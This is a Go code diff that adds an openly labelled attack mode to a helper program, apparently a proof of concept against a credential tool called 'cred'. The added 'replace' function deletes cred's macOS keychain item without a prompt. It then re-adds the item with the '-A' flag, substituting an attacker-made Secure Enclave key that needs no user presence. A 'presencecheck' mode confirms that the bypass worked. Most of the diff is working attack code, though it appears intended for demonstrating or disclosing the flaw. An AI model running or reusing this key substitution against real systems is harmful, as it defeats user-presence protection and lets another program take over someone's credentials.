@@ -84,12 +84,53 @@ func run(name string) error {
 	return nil
 }
 
+// replace puts the attacker's own key, which needs no user presence, where
+// cred keeps its key. -A lets every program read the item, so cred reads it
+// without a keychain prompt.
+func replace() error {
+	blob, pub, err := seCreateKeyWithoutPresence()
+	if err != nil {
+		return err
+	}
+	b, _ := json.Marshal(struct{ Blob, Pub []byte }{blob, pub})
+	// Deleting the item needs no prompt, while overwriting it does.
+	if out, err := exec.Command("/usr/bin/security", "delete-generic-password",
+		"-s", service, "-a", "_se_key_native").CombinedOutput(); err != nil {
+		return fmt.Errorf("security delete: %w: %s", err, out)
+	}
+	cmd := exec.Command("/usr/bin/security", "add-generic-password", "-A",
+		"-s", service, "-a", "_se_key_native", "-w", string(b))
+	if out, err := cmd.CombinedOutput(); err != nil {
+		return fmt.Errorf("security add: %w: %s", err, out)
+	}
+	fmt.Fprintln(os.Stderr, "OTHER PROGRAM replaced the key with its own key (no user presence)")
+	return nil
+}
+
 func main() {
-	if len(os.Args) != 2 {
-		fmt.Fprintln(os.Stderr, "usage: cred <name>")
+	var err error
+	switch {
+	case len(os.Args) == 2 && os.Args[1] == "replace":
+		err = replace()
+	case len(os.Args) == 2 && os.Args[1] == "presencecheck":
+		// Runs cred's check on the key stored in the item (the attacker's key
+		// after replace), which this program can read because it added it.
+		out, e := exec.Command("/usr/bin/security", "find-generic-password", "-s", service, "-a", "_se_key_native", "-w").Output()
+		if e != nil {
+			err = e
+			break
+		}
+		var key struct{ Blob, Pub []byte }
+		if err = json.Unmarshal([]byte(strings.TrimSpace(string(out))), &key); err == nil {
+			fmt.Fprintf(os.Stderr, "stored key refuses to work without user presence: %v\n", seRequiresPresence(key.Blob))
+		}
+	case len(os.Args) == 2:
+		err = run(os.Args[1])
+	default:
+		fmt.Fprintln(os.Stderr, "usage: cred replace | cred <name>")
 		os.Exit(2)
 	}
-	if err := run(os.Args[1]); err != nil {
+	if err != nil {
 		fmt.Fprintln(os.Stderr, "Error:", err)
 		os.Exit(1)
 	}
